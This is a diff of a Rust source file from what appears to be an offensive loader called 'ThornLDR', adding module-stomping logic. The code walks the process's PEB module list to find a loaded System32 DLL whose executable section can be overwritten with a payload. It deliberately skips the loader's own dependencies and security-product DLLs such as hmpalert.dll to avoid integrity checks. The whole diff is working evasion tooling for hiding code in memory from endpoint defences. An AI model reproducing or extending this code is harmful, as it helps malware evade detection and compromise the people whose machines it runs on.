@@ -14,12 +14,144 @@
 //     +0x60  BaseDllName.Buffer      *const u16
 
 use core::arch::asm;
+use crate::loader::{pe_num_sections, pe_first_section};
+
+const SCN_MEM_EXECUTE: u32 = 0x2000_0000;
+const SCN_MEM_READ:    u32 = 0x4000_0000;
 
 #[inline(always)]
 unsafe fn get_peb() -> *mut u8 {
     let peb: *mut u8;
     asm!("mov {}, gs:[0x60]", out(reg) peb, options(nostack, nomem));
     peb
+}
+
+/// Size of the first RX section in `module_base`, or 0 if none.
+unsafe fn find_rx_section_size(module_base: *const u8) -> u32 {
+    for i in 0..pe_num_sections(module_base) {
+        let sec   = pe_first_section(module_base).add(i as usize * 40);
+        let chars = (sec.add(36) as *const u32).read_unaligned();
+        if (chars & SCN_MEM_EXECUTE) != 0 && (chars & SCN_MEM_READ) != 0 {
+            return (sec.add(8) as *const u32).read_unaligned(); // VirtualSize
+        }
+    }
+    0
+}
+
+/// VirtualAddress of the first RX section in `module_base`, or 0 if none.
+unsafe fn find_rx_section_rva(module_base: *const u8) -> u32 {
+    for i in 0..pe_num_sections(module_base) {
+        let sec   = pe_first_section(module_base).add(i as usize * 40);
+        let chars = (sec.add(36) as *const u32).read_unaligned();
+        if (chars & SCN_MEM_EXECUTE) != 0 && (chars & SCN_MEM_READ) != 0 {
+            return (sec.add(12) as *const u32).read_unaligned(); // VirtualAddress
+        }
+    }
+    0
+}
+
+/// Return true only if the DLL lives directly in System32 or SysWOW64.
+/// Security products install hook DLLs into subdirectories of System32
+/// (e.g. System32\SophosED\SophosED.dll) — those have self-integrity checks.
+#[inline(always)]
+unsafe fn is_in_system32(
+    full_buf:        *const u16,
+    full_name_chars: usize,
+    base_chars:      usize,
+) -> bool {
+    if full_buf.is_null() || full_name_chars < base_chars + 9 { return false; }
+    let slash_idx = full_name_chars - base_chars - 1;
+    if slash_idx < 8 { return false; }
+
+    const SYS32:  [u16; 8] = [b's' as u16, b'y' as u16, b's' as u16, b't' as u16,
+                               b'e' as u16, b'm' as u16, b'3' as u16, b'2' as u16];
+    const SYSWOW: [u16; 8] = [b's' as u16, b'y' as u16, b's' as u16, b'w' as u16,
+                               b'o' as u16, b'w' as u16, b'6' as u16, b'4' as u16];
+
+    let start = slash_idx - 8;
+    let mut ok32 = true;
+    let mut okwow = true;
+    let mut i = 0;
+    while i < 8 {
+        let c  = *full_buf.add(start + i);
+        let cl = if c >= b'A' as u16 && c <= b'Z' as u16 { c + 0x20 } else { c };
+        if cl != SYS32[i]  { ok32  = false; }
+        if cl != SYSWOW[i] { okwow = false; }
+        if !ok32 && !okwow { return false; }
+        i += 1;
+    }
+    true
+}
+
+/// Case-insensitive UTF-16 vs ASCII comparison.
+#[inline(always)]
+unsafe fn utf16_eq_ascii(buf: *const u16, ascii: &[u8]) -> bool {
+    let n = ascii.len();
+    let mut i = 0;
+    while i < n {
+        let c  = *buf.add(i);
+        let cl = if c >= b'A' as u16 && c <= b'Z' as u16 { c + 0x20 } else { c };
+        if cl != ascii[i] as u16 { return false; }
+        i += 1;
+    }
+    true
+}
+
+/// DLLs that must never be stomped — either called by ThornLDR itself or
+/// security products with self-integrity checks.
+unsafe fn is_denied(buf: *const u16, chars: usize) -> bool {
+    match chars {
+        9  => utf16_eq_ascii(buf, b"ntdll.dll"),
+        11 => utf16_eq_ascii(buf, b"hmpalert.dll"),
+        12 => utf16_eq_ascii(buf, b"kernel32.dll"),
+        14 => utf16_eq_ascii(buf, b"kernelbase.dll"),
+        _  => false,
+    }
+}
+
+/// Walk the PEB and return the base address + RX section RVA of the first
+/// loaded DLL whose RX section is large enough to hold `size_of_image` bytes,
+/// that is not the current module and not on the deny list.
+/// Returns (null, 0) on failure.
+pub(crate) unsafe fn find_stomp_target(
+    size_of_image: usize,
+    self_addr:     *const u8,
+) -> (*const u8, u32) {
+    let peb  = get_peb();
+    let ldr  = (peb.add(0x18) as *const *mut u8).read();
+    let head = ldr.add(0x10) as *mut *mut u8;
+    let mut entry = (*head) as *mut u8;
+
+    while entry as *mut *mut u8 != head {
+        let full_name_bytes = (entry.add(0x48) as *const u16).read_unaligned() as usize;
+        let full_name_buf   = (entry.add(0x50) as *const *const u16).read_unaligned();
+        let name_bytes      = (entry.add(0x58) as *const u16).read_unaligned() as usize;
+        let name_buf        = (entry.add(0x60) as *const *const u16).read_unaligned();
+        let dll_base        = (entry.add(0x30) as *const *const u8).read_unaligned();
+        let ldte_size       = (entry.add(0x40) as *const u32).read_unaligned() as usize;
+
+        let name_chars      = name_bytes      / 2;
+        let full_name_chars = full_name_bytes / 2;
+
+        let is_self = !dll_base.is_null()
+            && self_addr >= dll_base
+            && self_addr <  dll_base.add(ldte_size);
+
+        if !is_self
+            && !dll_base.is_null()
+            && !name_buf.is_null()
+            && find_rx_section_size(dll_base) >= size_of_image as u32
+            && !is_denied(name_buf, name_chars)
+            && is_in_system32(full_name_buf, full_name_chars, name_chars)
+        {
+            let rva = find_rx_section_rva(dll_base);
+            return (dll_base, rva);
+        }
+
+        entry = (*(entry as *const *mut u8)) as *mut u8;
+    }
+
+    (core::ptr::null(), 0)
 }
 
 /// Compare a UTF-16 buffer (length = `chars` UTF-16 code units)
